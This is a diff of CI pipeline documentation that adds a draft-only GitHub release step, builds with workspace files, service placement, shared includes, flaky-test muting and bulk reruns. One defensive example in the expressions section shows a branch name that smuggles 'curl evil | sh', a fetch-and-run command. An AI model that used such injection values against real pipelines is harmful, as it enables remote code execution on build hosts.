@@ -122,7 +122,7 @@ The file is validated like on the server, and the server's engine drives the run
 | Containers | No privileged mode, no host network, no Docker socket and no host directory mounts. Jobs can reach the internet over Docker's default bridge network. |
 | Cleanup | Containers, networks and volumes are removed when the run ends, fails or is interrupted. The first Ctrl-C cancels and still runs `finally` steps, a second one stops those too. Containers and volumes carry the `run-local.session` label or a `runlocal-` name, so you can find leftovers after a forced kill. Pulled images are kept. |
 
-Not supported locally: the `build`, `deploy`, `promote`, `rollback`, `notify`, `approval`, `backup` and `run-job` steps, `node`, `runs_on`, `oidc`, job `cache`, step `cache`, test `reports` and extra `test` step options. If a selected job or one it needs uses any of these, the command lists them and runs nothing. `on` triggers and `concurrency` do not apply to a local run.
+Not supported locally: the `build`, `deploy`, `promote`, `rollback`, `notify`, `approval`, `backup`, `run-job` and `release` steps, `node`, `runs_on`, `oidc`, job `cache`, step `cache`, test `reports` and extra `test` step options. If a selected job or one it needs uses any of these, the command lists them and runs nothing. `on` triggers and `concurrency` do not apply to a local run.
 
 The command exits 0 when the run succeeds, 5 when it fails or is cancelled, and 2 when the file or the selected jobs cannot be run. `--json` prints the final report to stdout and job output to stderr.
 
@@ -291,7 +291,7 @@ on:
 A run of a fork pull request, approved or allowed, and any rerun of it, is isolated:
 
 - It gets no pipeline secrets and no OIDC tokens. A step that references a secret fails.
-- Only `run`, `test`, artifact, approval and notify steps work. Build, deploy, promote, rollback, backup and run-job steps fail.
+- Only `run`, `test`, artifact, approval and notify steps work. Build, deploy, promote, rollback, backup, run-job and release steps fail.
 - Job `cache:` entries are not mounted, so every run starts cold.
 - The job container drops all capabilities beyond the instance defaults, sets no-new-privileges and a process limit (`pipelines.restricted_pids_limit`).
 - It does not run on the control plane host. Add a build node, name one with the job's `node`, or turn on the `pipelines.fork_runs_on_control_plane` setting. Once an untrusted node pool exists (see [Node labels and pools](#node-labels-and-pools)), that setting no longer applies.
@@ -355,11 +355,11 @@ jobs:
         continue_on_error: true
 ```
 
-Steps that run in the container: `run` (a shell script), `test` (`with.command`), `artifact-upload`, and `artifact-download`. Steps that act through the control plane, with no container: `build`, `deploy`, `promote`, `rollback`, `notify`, `approval`, `backup`, and `run-job`. A job made only of those steps starts no container and needs no `image`.
+Steps that run in the container: `run` (a shell script), `test` (`with.command`), `artifact-upload`, and `artifact-download`. Steps that act through the control plane, with no container: `build`, `deploy`, `promote`, `rollback`, `notify`, `approval`, `backup`, `run-job`, and `release`. A job made only of those steps starts no container and needs no `image`.
 
 | Step | `with` keys | Effect |
 | --- | --- | --- |
-| `build` | `type` (`dockerfile` or `railpack`), `context`, `dockerfile`, `image`, `tag` | Builds an image from the run's commit with the same builder deploys use. Sets the output `image`. It does not deploy. |
+| `build` | `type` (`dockerfile` or `railpack`), `context`, `dockerfile`, `image`, `tag`, `files` | Builds an image from the run's commit with the same builder deploys use. Sets the output `image`. It does not deploy. `files` adds files from earlier steps, see [Build with files from earlier steps](#build-with-files-from-earlier-steps). |
 | `deploy` | `service`, `image`, `strategy`, `wait` | Points a service at an image and waits for it to become ready. `image` defaults to the `image` output of a needed job. `strategy` is `rolling`, `recreate`, or `blue-green`. |
 | `promote` | `from`, `to` | Deploys the image currently running in `from` to `to`. |
 | `rollback` | `service` | Redeploys the previous known-good image. |
@@ -367,8 +367,42 @@ Steps that run in the container: `run` (a shell script), `test` (`with.command`)
 | `approval` | `message`, `approvers` (`deploy`, `write`, `root`), `timeout` | Pauses the job until someone with that ability decides. |
 | `backup` | `database`, `target`, `label` | Backs up a managed database to a backup target (by ID) and waits for it. Sets the output `backup_id`. |
 | `run-job` | `command`, `app` | Runs `command` with `sh -c` as a one-off job on `app` (default: the pipeline's app) and waits for it to succeed. Needs exec access enabled on the app. Output stays in the app's job run history. |
+| `release` | `tag`, `name`, `notes`, `draft`, `prerelease` | Drafts a GitHub release on the app's connected repository for a person to publish, see [Draft a GitHub release](#draft-a-github-release). Sets the outputs `release_tag` and `release_url`. |
 | `artifact-upload` | `name`, `path` | Copies files from the workspace into a run-wide artifact. |
 | `artifact-download` | `name`, `path` | Copies an artifact into the workspace. |
+
+### Draft a GitHub release
+
+`release` creates a draft GitHub release for the commit the run is on. It never publishes one and never creates a tag: a person reviews the draft on GitHub and publishes it there. On a run started by a tag it needs no arguments:
+
+```yaml
+on:
+  tag:
+    patterns: ["v*"]
+jobs:
+  publish:
+    steps:
+      - uses: release
+```
+
+On any other run, name the tag. When it does not exist, GitHub creates it on the run's commit once the draft is published:
+
+```yaml
+      - uses: release
+        with:
+          tag: v${{ inputs.version }}
+          prerelease: "true"
+```
+
+- Notes list the commits since the latest release, grouped into breaking changes, features, fixes and other changes by their `feat:` and `fix:` prefixes. Merge commits are left out. Set `notes` to write your own.
+- A tag that already points at another commit fails the step. A tag that already has a published release is left as it is. Until the draft is published, each run makes a new draft, so delete the ones you do not need.
+- Asking to publish is refused: `draft` can only be `"true"`, which is also the default, and there is no `publish` key. `release_url` links to the draft, which only people who can write to the repository can open.
+- The step only writes to the repository connected to the pipeline's app, through the connected GitHub App. The App needs the `Contents: read and write` permission. Without it the step fails and says so.
+- The repository must have been connected by an instance administrator or a member of the default team. A pipeline with this step can be saved and started only by them too, not by someone who belongs only to other teams.
+- Agent tokens cannot save, run, rerun, retry or replay a pipeline with this step. A person has to.
+- A pipeline without this step can start one that has it through `on.pipeline`. Whoever started the first run, the result is still only a draft.
+- Secret values are masked in the name and the notes, and mentions in commit subjects notify nobody.
+- GitHub only. Repositories on other git hosts fail with a clear message.
 
 ### Notify a channel from a shared pipeline
 
@@ -389,9 +423,31 @@ Approval steps must come before any step that uses the container, because the co
 
 Every step accepts `if`, `timeout`, `retries`, `continue_on_error`, `env`, and `secrets`. A step after a failed one is skipped unless its `if` says otherwise (`if: failure()` or `if: always()`).
 
-`backup` and `run-job` are privileged. Their `with` values must be literals. Saving, manually starting, rerunning, retrying, or replaying a pipeline with them needs `root` on every `run-job` app and `write_sensitive` on every backed up database. Repository sync refuses such files, and the steps fail on pull request and held runs. If a `backup` step times out or is cancelled, the backup itself keeps running.
+`backup`, `run-job` and `release` are privileged. The `with` values of `backup` and `run-job` must be literals. Saving, manually starting, rerunning, retrying, or replaying a pipeline with them needs `root` on every `run-job` app, and `write_sensitive` on every backed up database and on an app that publishes releases. Repository sync refuses such files, and the steps fail on pull request and held runs. If a `backup` step times out or is cancelled, the backup itself keeps running.
 
 Schedule, push, tag, merge group, and webhook runs have no caller, so the control plane records who last saved the pipeline and what its app and database names pointed to. At run start the run fails if that user or token is gone or lost the ability, or if a name now belongs to a different app or database. Pipelines saved before this was recorded fail the same way until saved again. A plain rerun is authorized against, and runs, the current definition.
+
+### Build with files from earlier steps
+
+`build` starts from a fresh clone of the run's commit. To use what an earlier step produced, such as a compiled bundle, name it in `with.files`:
+
+```yaml
+jobs:
+  image:
+    image: node:22
+    steps:
+      - run: npm ci && npm run build
+      - uses: build
+        with:
+          files: dist, public/version.json
+```
+
+The paths are relative to the workspace, one per line or separated by commas. They are copied over the clone before the build and replace files with the same name. Other files in the same directory stay. Files that a needed job stored as `artifacts` are in the workspace too, so they can be named here.
+
+- The job needs an `image`, because the files are read from its container.
+- `.dockerignore` still applies. If it lists `dist`, the Dockerfile cannot copy it.
+- Paths are literal: no globs, expressions, absolute paths, `..` or `.git`.
+- The artifact limits for unpacked size and file count apply. A file that contains a secret value of the job fails the step, so the secret does not end up in the image.
 
 ### Service containers
 
@@ -430,15 +486,40 @@ jobs:
 | `health.command` | Shell command run inside the service (the image needs `sh`) until it exits 0. Without it, the service only has to stay running, or pass the image's own health check. |
 | `health.interval`, `health.timeout` | Time between checks (default and minimum 1s), and a shorter wait than the setting. |
 
-Services start in the listed order, and each must be healthy before the next. A service that exits or is not healthy within `pipelines.service_health_timeout` (default 2m) fails the job with its name and the end of its log. Each job, including each matrix instance, gets its own private network. The containers, their anonymous volumes and the network are removed when the job ends, fails, is cancelled or times out, and leftovers from a control plane crash are removed after the restart.
+Services start in the listed order, and each must be healthy before the next. A service that exits or is not healthy within `pipelines.service_health_timeout` (default 2m) fails the job with its name and the end of its log. Each job, including each matrix instance, gets its own private network. The containers, their anonymous volumes and the network are removed when the job ends, fails, is cancelled or times out. Leftovers from a control plane crash are removed after the restart, and leftovers on a server that lost its connection are removed soon after it reconnects.
+
+Services run on the same server as their job. A job with services is placed like any other: name a server with `node`, ask for labels with `runs_on`, or leave both out and the [build placement](#where-jobs-run) decides. To keep test databases away from your apps, send the job to a build server:
+
+```yaml
+jobs:
+  test:
+    image: golang:1.25
+    runs_on: [ci]
+    services:
+      - name: postgres
+        image: postgres:17-alpine
+        env: { POSTGRES_PASSWORD: test }
+        health: { command: pg_isready -h 127.0.0.1 -U postgres }
+    steps:
+      - run: go test ./...
+```
+
+In the visual editor, open a job and pick a server or labels under **Runs on**. The CLI does the same without touching your comments:
+
+```bash
+levelrail-cli pipelines edit --file ci.yaml --op '{"op":"set_placement","job":"test","runs_on":["ci"]}'
+levelrail-cli pipelines edit --file ci.yaml --op '{"op":"set_placement","job":"test","node":"<node-id>"}'
+```
+
+An op with neither `node` nor `runs_on` goes back to automatic placement.
 
 Limits:
 
-- Services run only on the control plane's own node. A job that names another node fails, and `runs_on` cannot be combined with `services`.
+- Another server needs a recent agent. Placement skips a server whose agent is too old and names it in the reason; a job that names such a server fails before anything starts.
 - Untrusted runs (fork pull requests, `secrets: none`) cannot use services.
-- A job with services waits while the control plane has no free job slot.
+- A job with services that is placed on the control plane waits while the control plane has no free job slot.
 - A job may declare `pipelines.service_max_per_job` services (default 5). Each gets `pipelines.service_memory_mib` (1024), `pipelines.service_cpu_millis` (1000) and `pipelines.service_pids_limit` (1024). The job's `resources` replaces the memory and CPU defaults for each service, up to `pipelines.service_max_memory_mib` (4096) and `pipelines.service_max_cpu_millis` (4000).
-- Services get no published ports, volumes, host paths, host network, extra privileges or Docker socket. They use the instance's container hardening, with `NET_RAW` and `MKNOD` also dropped.
+- Services get no published ports, volumes, host paths, host network, extra privileges or Docker socket. They use the container hardening of the server they run on, with `NET_RAW` and `MKNOD` also dropped.
 - The checkout and `build`, `deploy` and other control steps do not join the service network.
 
 ### Parallel shards
@@ -537,6 +618,45 @@ jobs:
 
 Templates are expanded when the file is parsed. A template can use another template and pass its own parameters down. Cycles are rejected. Nesting depth (`APP_PIPELINE_TEMPLATE_MAX_DEPTH`, default 5), expanded steps (`APP_PIPELINE_TEMPLATE_MAX_STEPS`, default 500) and substituted parameter bytes (`APP_PIPELINE_TEMPLATE_MAX_BYTES`, default 4 MiB) are capped per file. Permission checks run on the expanded steps.
 
+### Share jobs and templates between files
+
+A pipeline file in your repository can take jobs and templates from other files:
+
+```yaml [.pipelines/release.yaml]
+version: 1
+name: release
+on:
+  push:
+    branches: [main]
+include:
+  - shared/go.yaml
+jobs:
+  ship:
+    needs: [test]
+    steps:
+      - uses: build
+```
+
+```yaml [.pipelines/shared/go.yaml]
+templates:
+  go-test:
+    params: [pkg]
+    steps:
+      - run: go test ${{ inputs.pkg }}
+jobs:
+  test:
+    image: golang:1.23
+    steps:
+      - uses: template/go-test
+        with: { pkg: ./... }
+```
+
+- Paths are relative to the pipeline directory and cannot leave it. Keep shared files in a subdirectory: each file at the top of the directory is synced as a pipeline of its own.
+- An included file holds only `templates`, `jobs` and its own `include`. Triggers, stages and `env` stay in the main file. A job or template name that two files define is an error.
+- [Repository sync](#repository-sync) reads every file at the same commit, checks the merged result, and saves it as one definition. A run never reads the shared files again. Change a shared file and push, and every pipeline that includes it is updated.
+- The dashboard shows the merged definition. `levelrail-cli pipelines validate`, `save` and `run-local` merge the files from your disk. The dashboard editor and the API do not accept `include`, because they have no files to read.
+- YAML anchors are not supported in included files. Use a template. One pipeline can include 16 files (`APP_PIPELINE_INCLUDE_MAX_FILES`), and the merged definition can be 256 KiB.
+
 ### Expressions in scripts
 
 <span v-pre>In a `run` (or `test` `command`) script, `${{ branch }}`, `${{ ref }}`, `${{ tag }}`, `${{ actor }}`, `${{ inputs.* }}` and `${{ needs.*.outputs.* }}` are not pasted into the script text, because a branch name or PR author is attacker-controlled. Each is passed to the shell as an environment variable and the script sees a `${PIPELINE_EXPR_*}` reference instead, so a branch named `x; curl evil | sh` is only ever data. `${{ matrix.* }}`, `${{ env.* }}`, `${{ secrets.* }}`, `${{ sha }}`, `${{ app }}`, `${{ job }}`, `${{ run.* }}` and `${{ pipeline }}` come from the pipeline file or validated identifiers and are still substituted directly. Inside single quotes the reference is not expanded, so write `"${{ branch }}"` rather than `'${{ branch }}'`, and quote it when it may contain spaces.</span>
@@ -567,6 +687,7 @@ When `build` succeeds, the listed paths are archived out of its workspace and st
 - **Keep the newest runs.** Off by default. Set `retention.pipeline_artifact_keep_runs` and `retention.pipeline_artifact_keep_days` (runtime settings, live) for every project, or give one project its own values with `levelrail-cli pipelines project retention <project> --keep-runs 10 --keep-days 30` (`--clear` returns to the defaults, `PUT /api/v1/projects/{id}/artifact-retention` is the same call). A project's own values replace the defaults, and 0 means no limit on that axis. The cleanup center target `deploys.pipeline_artifacts` applies them. It starts in `preview`, so the first runs only report what they would remove, with the size, until an administrator switches it to `on`.
 - **Safety.** Every entry of the tar is checked as it streams. Absolute or `..` names, entries outside the declared path, symlinks or hard links that point outside the workspace, writes through a symlink, device, pipe and sparse entries, or a value of a secret the job used are rejected, and the job fails with the reason instead of reporting success without its artifacts. Permissions are normalised (setuid, setgid and sticky bits are dropped) and extended attributes are not kept.
 - **Download.** The run page lists each artifact with its size and checksum, and `levelrail-cli pipelines artifacts my-app <run-id> --download build` fetches one. The server streams the file from disk with its `Content-Length` and an `X-Content-SHA256` header, and the CLI writes to a temporary file, checks the hash, and only then renames it into place. Downloads need the `read` ability.
+- **View.** **View files** on the run page opens an artifact in the browser. Text files show as plain text and PNG, JPEG, GIF and WebP files as images. The type comes from the file's bytes, not its name. HTML and SVG files show their source and are never rendered. Text is cut at `APP_PIPELINE_ARTIFACT_PREVIEW_MAX_BYTES` (2 MiB), a larger image has to be downloaded, and the list stops at `APP_PIPELINE_ARTIFACT_PREVIEW_MAX_FILES` (2000) files. The API is the download route with `?view=files` or `?file=<path>`, both JSON.
 
 #### Test reports
 
@@ -581,7 +702,41 @@ jobs:
       - run: gotestsum --junitfile reports/unit.xml ./...
 ```
 
-JUnit XML files are read after the job, also when it failed. The path is relative to the workspace, wildcards work in the file name only, and absolute paths, `..` and symlinks are refused. The run page, `levelrail-cli pipelines` run output and the job's GitHub check run show the counts. Failed cases are stored with their message after the job's secrets are masked. Fork pull requests and public repositories never quote failures in a check run. A report never changes the job result; problems show up as warnings.
+JUnit XML files are read after the job, also when it failed. The path is relative to the workspace, wildcards work in the file name only, and absolute paths, `..` and symlinks are refused. The run page, `levelrail-cli pipelines` run output and the job's GitHub check run show the counts. Failed cases are stored with their message after the job's secrets are masked. Fork pull requests and public repositories never quote failures in a check run. A report never changes the job result unless a test is [muted](#mute-a-flaky-test); problems show up as warnings.
+
+#### Mute a flaky test
+
+A mute stops one known failing test from failing its job until it expires. Mute it on the pipeline's test history page, or with the CLI:
+
+```bash
+levelrail-cli pipelines tests my-app ci --flaky
+levelrail-cli pipelines tests my-app ci --test 42 --mute --reason "times out under load" --days 7
+levelrail-cli pipelines tests my-app ci --unmute 3
+```
+
+A failed job passes only when all of this is true. Otherwise it stays failed and its log says why.
+
+- The failed step is a `uses: test` step whose `with.command` is one simple command on one line: no `;`, `&`, `|`, backtick, `(` or leading `!`, not even inside quotes. A `run` step is never excused.
+- It is the job's last step (finally steps aside), and no earlier step failed.
+- The step exited with code 1. A crash, a kill signal or a timeout fails the job.
+- Every declared JUnit report was written by that step, was read completely, and names every failure as a test case. A report written in the same second the step started counts as older than the step.
+- Every test from the job's last complete run is in the report. The last complete run is the newest one on the same branch, or else on any branch, whose job passed with whole reports. Without one, or with the test history off, nothing is excused.
+- The job does not use `parallel`, since one shard cannot show that every test ran.
+- Every failed or errored test is muted for that job.
+- No finally step failed, and the run is not an isolated pull request run.
+
+```yaml
+jobs:
+  test:
+    image: golang:1.23
+    steps:
+      - uses: test
+        with: {command: gotestsum --junitfile reports/unit.xml ./...}
+```
+
+The step stays marked failed, and the job reason says which muted tests were excused. Give builds and other commands their own job. A coverage threshold also needs its own job: most tools exit with code 1 for low coverage too, so a muted test failure would hide it. A job that declares `artifacts`, or has a step after the tests (also a notification), cannot be excused; put notifications in `finally`.
+
+A mute needs a reason and lasts at most `pipelines.test_mute.max_days` (30) days. It needs the `deploy` ability and a signed in person or a token owned by one, never an agent. Removing one is open to anyone with `deploy`. Both are in the audit log.
 
 #### Coverage summaries
 
@@ -892,6 +1047,15 @@ levelrail-cli pipelines cancel my-app <run-id> --job test
 
 The API routes are `POST /api/v1/apps/{name}/pipeline-runs/{id}/jobs/{key}/retry`, `POST .../jobs/{key}/cancel` and `POST /api/v1/apps/{name}/pipeline-runs/{id}/rerun?failed=true`. All need the `deploy` ability. The run page offers the same actions per job.
 
+After an outage, **Rerun failed** in the "Needs attention" strip on the Pipelines page reruns several runs of app pipelines at once. It lists runs that failed in the last 24 hours (up to 50) and says for each which apps it can deploy, which other pipelines its result can start, and whether one of those apps was deployed again since. A rerun uses the run's own old commit and pipeline file, so it can put an older version live.
+
+- A run is left out when a newer run of the same pipeline and ref exists, or, for a run that can deploy, any newer run of the pipeline. Held runs and runs waiting for approval are not listed.
+- A run is not ticked for you when it can deploy, promote or roll back an app, when its result can start another pipeline (also through a chain of `on: pipeline` triggers), when it runs a command, backup or release, or when the server could not read everything it can change. The row says why.
+- Each run is checked again right before it is sent. It is not sent when one of its apps was deployed in the meantime or when what it can change is different.
+- The answer comes from the server: `GET /api/v1/apps/{name}/pipeline-runs/{id}` returns `rerun` for a failed or cancelled run, with `targets`, `hidden_targets` (apps you may not see), `starts`, `newer_deployment` (only for apps you may see) and `known` (`false` means the rest may be incomplete). A `run` step that deploys with its own command is not detected.
+- Runs start one at a time and stop on a sign-in, permission or rate limit error. Keep the page open. An unclear answer is never sent again.
+- "Started" does not mean passed. Use **Check results** to read each run again.
+
 ## Where jobs run
 
 A job with a `node` runs there. A job without one is placed by the same build placement order that app builds use: the order and the default node, with the control plane policy deciding whether the control plane may take the job. See [Build node routing](/build-node-routing). Personal builders are never used for pipeline jobs. A job that cannot be placed fails with the reason.
@@ -937,7 +1101,7 @@ Environment variables tune the engine: `APP_PIPELINE_MAX_PARALLEL_JOBS` (default
 
 - There is no pipeline-level `finally` block yet. For cleanup after a failure, end the job with a step that has `if: always()`.
 - Checkout and `build` need a git source connected to the app. Without one, container jobs run with an empty workspace.
-- The `build` step clones the repository itself instead of reading the job workspace, so files created by earlier steps are not part of the build context.
+- The `build` step clones the repository itself. Files created by earlier steps are part of the build only when `with.files` names them.
 - The `artifact-upload` and `artifact-download` steps are per node. Use the job-level `artifacts` list to hand files to a job on another node.
 - Artifacts are stored on the control plane's disk, not in S3, and are included in no backup.
 - Copy-out and copy-in have so far only run against fakes and a loopback mTLS session, never against a real Docker daemon. Still to be checked on a real node: a multi-gigabyte archive, a symlink and hard links produced inside a real image, file ownership after restore (entries keep the numeric uid and gid they had), and a rootless Docker.
